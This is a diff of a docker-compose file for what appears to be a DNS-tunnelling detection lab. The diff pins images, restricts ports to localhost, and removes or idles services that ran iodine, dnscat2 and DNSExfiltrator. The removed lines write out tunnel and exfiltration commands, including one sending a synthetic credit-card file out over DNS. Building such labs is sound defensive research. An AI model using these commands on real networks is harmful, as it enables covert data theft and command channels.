@@ -1,13 +1,13 @@
 services:
   resolver:
     container_name: resolver
-    image: ubuntu/bind9:latest
+    image: ubuntu/bind9@sha256:45d541e9688f2c9010d22a78200117b66ed2df31b78f3464876f7e6e15cfaf77  # ubuntu/bind9:latest (Ubuntu 25.04 base) as built 2025-11-24
     environment:
       - BIND9_USER=root
       - TZ=Europe/Berlin
     ports:
-      - 9999:53/tcp
-      - 9999:53/udp
+      - 127.0.0.1:9999:53/tcp
+      - 127.0.0.1:9999:53/udp
     volumes:
       - ./resolver/config:/etc/bind
       - ./resolver/cache:/var/cache/bind
@@ -41,9 +41,9 @@ services:
 
   dnscollector:
     container_name: dnscollector
-    image: dmachard/dnscollector:latest
+    image: dmachard/dnscollector@sha256:f65dbd8d80dfe6a0d6825a76d8cdeeab589e07cf0af3c782e527bc2158413d01  # dmachard/dnscollector:latest as built 2026-11-19
     network_mode: service:resolver
-    user: root
+    user: "0"
     cap_add:
       - NET_ADMIN
       - NET_RAW
@@ -60,7 +60,7 @@ services:
 
   root-simulator:
     container_name: root-simulator
-    image: ubuntu/bind9:latest
+    image: ubuntu/bind9@sha256:45d541e9688f2c9010d22a78200117b66ed2df31b78f3464876f7e6e15cfaf77  # ubuntu/bind9:latest (Ubuntu 25.04 base) as built 2025-11-24
     environment:
       - BIND9_USER=root
       - TZ=Europe/Berlin
@@ -77,7 +77,7 @@ services:
 
   tld-simulator:
     container_name: tld-simulator
-    image: ubuntu/bind9:latest
+    image: ubuntu/bind9@sha256:45d541e9688f2c9010d22a78200117b66ed2df31b78f3464876f7e6e15cfaf77  # ubuntu/bind9:latest (Ubuntu 25.04 base) as built 2025-11-24
     environment:
       - BIND9_USER=root
       - TZ=Europe/Berlin
@@ -93,68 +93,15 @@ services:
     restart: unless-stopped
     profiles:
       - essential
-
-  iodine-server:
-    container_name: iodine-server
-    build: ./iodine-server
-    profiles: ["iodine"]
-    privileged: true
-    cap_add:
-      - NET_ADMIN
-    networks:
-      server-network:
-        ipv4_address: 192.168.3.3
-    restart: no
-    entrypoint: ["iodined", "-P", "password", "-f", "10.0.0.1", "tunnel.com"]
-
-  iodine-client:
-    container_name: iodine-client
-    build: ./iodine-client
-    profiles: ["iodine"]
-    privileged: true
-    cap_add:
-      - NET_ADMIN
-    dns:
-      - 172.16.0.2
-    networks:
-      client-network:
-        ipv4_address: 172.16.0.10
-    restart: no
-    entrypoint: ["iodine", "-f", "-L0", "-r", "-T", "A", "-O", "Base32", "-I", "5", "-M", "100", "-m", "20", "-L", "1", "-P", "password", "172.16.0.2", "tunnel.com"]
-
-  dnscat2-client:
-    container_name: dnscat2-client
-    profiles: ["dnscat2"]
-    build: ./dnscat2-client
-    volumes:
-      - ./dnscat2-client/dnscat2:/dnscat2/
-    entrypoint: ["./dnscat", "--dns", "domain=dnscat2-tunnel.com,type=AAAA", "--no-encryption"]
-    networks:
-      client-network:
-        ipv4_address: 172.16.30.30
-    dns:
-      - 172.16.0.2
-
-  dnscat2-server:
-    container_name: dnscat2-server
-    profiles: ["dnscat2"]
-    build: ./dnscat2-server
-    tty: true       
-    stdin_open: true
-    volumes:
-      - ./dnscat2-server/dnscat2:/dnscat2/
-    entrypoint: ["ruby", "./dnscat2.rb", "dnscat2-tunnel.com", "--security=open"]
-    networks:
-      server-network:
-        ipv4_address: 192.168.3.3
-    
+        
   dnsexfiltrator-client:
     container_name: dnsexfiltrator-client
     profiles: ["dnsexfiltrator"]
     volumes:
       - ./dnsexfiltrator-client/data:/data/
     build: ./dnsexfiltrator-client
-    entrypoint: ["/bin/sh", "-c", "sleep 10 && mono DNSExfiltrator.exe /data/synthetic_cc_data_100.csv /data/domains.txt tunframe s=172.16.0.2 t=800000 l=60 e=base32 seq=ENC"]
+    init: true
+    entrypoint: ["sleep", "infinity"]
     networks:
       client-network:
         ipv4_address: 172.16.40.40
@@ -167,7 +114,8 @@ services:
     build: ./dnsexfiltrator-server
     volumes:
       - ./dnsexfiltrator-server/volume/:/app/
-    entrypoint: ["python3", "-u", "dnsExfiltrator.py", "-f", "domains.txt", "-p", "tunframe", "-o", "test", "-s", "ENC"]
+    init: true
+    entrypoint: ["sleep", "infinity"]
     networks:
       server-network:
         ipv4_address: 192.168.4.4
